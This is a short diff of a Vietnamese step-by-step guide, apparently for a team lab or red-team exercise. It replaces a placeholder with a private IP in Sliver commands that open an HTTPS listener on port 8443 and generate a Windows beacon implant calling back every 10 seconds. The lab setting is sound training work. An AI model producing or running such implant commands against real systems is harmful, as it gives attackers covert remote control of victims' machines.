@@ -19,7 +19,7 @@ Tài liệu hướng dẫn **từng lệnh copy-paste** cho **Cường (`02` —
 2. Trong dấu nhắc `sliver >`, mở **HTTPS listener** cổng `8443` và tạo **beacon Windows** (10 giây gọi về 1 lần):
    ```text
    https --lhost 0.0.0.0 --lport 8443
-   generate beacon --http https://<IP_ZT_KALI>:8443 --os windows --arch amd64 --seconds 10 --jitter 0 --save /tmp/sliver-implant.exe
+   generate beacon --http https://10.115.187.33:8443 --os windows --arch amd64 --seconds 10 --jitter 0 --save /tmp/sliver-implant.exe
    ```
    
 3. Mở **tab terminal khác** trên Kali để phục vụ file cho Cường tải:
